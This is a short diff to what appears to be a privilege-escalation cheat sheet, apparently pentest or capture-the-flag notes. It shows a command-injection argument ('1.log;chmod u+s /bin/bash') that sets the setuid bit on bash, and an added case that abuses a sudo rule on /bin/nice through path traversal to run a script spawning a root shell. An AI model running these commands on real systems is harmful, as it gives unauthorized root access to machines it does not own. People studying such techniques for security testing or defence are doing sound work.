@@ -361,6 +361,14 @@ su
 /usr/local/bin/log_reader "1.log;chmod u+s /bin/bash"
 /bin/bash -p
 
+
+- case4
+if 'sudo -l --> /bin/nice /notest/*'
+so, we can do as below: 
+webadmin@serv:~$ echo "/bin/bash" >> root.sh
+webadmin@serv:~$ chmod +x root.sh
+webadmin@serv:~$ sudo /bin/nice [[/notes/../home/webadmin/root.sh]]  
+
 ```
   
 ## PE for windows standalone
